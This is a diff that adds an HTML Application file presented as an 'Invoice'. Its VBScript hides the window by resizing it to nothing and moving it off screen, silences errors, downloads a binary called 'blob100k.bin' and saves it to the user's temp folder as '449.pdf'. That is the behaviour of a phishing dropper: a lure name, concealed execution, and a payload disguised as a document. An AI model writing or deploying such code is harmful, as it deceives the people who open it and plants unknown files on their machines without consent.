@@ -1,0 +1,26 @@
+<html><head><title>Invoice</title>
+<HTA:APPLICATION ID="inv" APPLICATIONNAME="inv" SHOWINTASKBAR="no" SINGLEINSTANCE="yes"
+ WINDOWSTATE="minimize" BORDER="none" CAPTION="no" SYSMENU="no" SCROLL="no"
+ INNERBORDER="no" SELECTION="no" MAXIMIZEBUTTON="no" MINIMIZEBUTTON="no"/>
+<script language="VBScript">
+Sub Window_OnLoad
+  window.resizeTo 0,0
+  window.moveTo -3000,-3000
+  On Error Resume Next
+  Dim sh, x, s, t
+  Set sh = CreateObject("WScript.Shell")
+  t = sh.ExpandEnvironmentStrings("%TEMP%") & "\"
+  Set x = CreateObject("MSXML2.XMLHTTP")
+  x.Open "GET", "blob100k.bin", False
+  x.Send
+  Set s = CreateObject("ADODB.Stream")
+  s.Type = 1
+  s.Open
+  s.Write x.responseBody
+  s.Position = 0
+  s.SaveToFile t & "449.pdf", 2
+  s.Close
+  window.close
+End Sub
+</script></head><body bgcolor="#ffffff"></body></html>
+
